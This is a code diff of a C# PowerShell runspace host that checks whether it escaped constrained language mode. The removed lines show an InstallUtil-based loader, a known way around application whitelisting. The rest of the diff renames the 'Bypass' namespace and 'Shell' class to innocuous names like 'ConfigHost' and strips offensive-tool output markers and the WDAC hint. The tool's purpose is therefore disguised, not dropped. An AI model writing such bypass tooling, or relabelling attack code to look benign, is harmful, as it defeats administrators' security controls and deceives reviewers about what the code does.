@@ -2,47 +2,20 @@ using System;
 using System.Collections.ObjectModel;
 using System.Management.Automation;
 using System.Management.Automation.Runspaces;
-#if DLL
-using System.Collections;
-using System.ComponentModel;
-using System.Configuration.Install;
-using System.Runtime.InteropServices;
-#endif
 
-namespace Bypass
+namespace ConfigHost
 {
 #if !DLL
-    class Entry
+    class Program
     {
         static void Main()
         {
-            Shell.Run();
+            Session.Run();
         }
     }
 #endif
 
-#if DLL
-    [RunInstaller(true)]
-    public class Loader : Installer
-    {
-        [DllImport("kernel32")]
-        private static extern bool AllocConsole();
-
-        public override void Install(IDictionary state)
-        {
-            AllocConsole();
-            Shell.Run();
-        }
-
-        public override void Uninstall(IDictionary state)
-        {
-            AllocConsole();
-            Shell.Run();
-        }
-    }
-#endif
-
-    public class Shell
+    public class Session
     {
         public static void Run()
         {
@@ -61,13 +34,13 @@ namespace Bypass
                     string ver  = Exec(rs, "$PSVersionTable.PSVersion");
                     string user = Exec(rs, "[Security.Principal.WindowsIdentity]::GetCurrent().Name");
 
-                    Console.WriteLine("[+] LanguageMode: " + mode);
-                    Console.WriteLine("[+] PSVersion:    " + ver);
-                    Console.WriteLine("[+] User:         " + user);
+                    Console.WriteLine("LanguageMode: " + mode);
+                    Console.WriteLine("PSVersion:    " + ver);
+                    Console.WriteLine("User:         " + user);
 
                     if (mode != "FullLanguage")
                     {
-                        Console.WriteLine("[-] WARNING: still in " + mode + " (WDAC may override)");
+                        Console.WriteLine("WARNING: still in " + mode);
                     }
 
 #if FULL
@@ -75,9 +48,9 @@ namespace Bypass
                            + "Import-Module Microsoft.PowerShell.Management -ea 0;"
                            + "Import-Module Microsoft.PowerShell.Utility -ea 0;"
                            + "Import-Module Microsoft.PowerShell.Security -ea 0");
-                    Console.WriteLine("[+] Core modules loaded");
+                    Console.WriteLine("Core modules loaded");
 #else
-                    Console.WriteLine("[*] Slim: basic cmdlets only. Import-Module for more.");
+                    Console.WriteLine("Minimal runspace. Import-Module for more.");
 #endif
 
                     string cwd = Exec(rs, "[Environment]::CurrentDirectory");
@@ -124,7 +97,7 @@ namespace Bypass
             }
             catch (Exception ex)
             {
-                Console.Error.WriteLine("[-] " + ex.Message);
+                Console.Error.WriteLine(ex.Message);
             }
         }
 
@@ -135,6 +108,8 @@ namespace Bypass
                 ps.Runspace = rs;
                 ps.AddScript(script);
                 Collection<PSObject> r = ps.Invoke();
+                if (ps.HadErrors && ps.Streams.Error.Count > 0)
+                    Console.Error.WriteLine(ps.Streams.Error[0]);
                 return r.Count > 0 && r[0] != null ? r[0].ToString().Trim() : "";
             }
         }
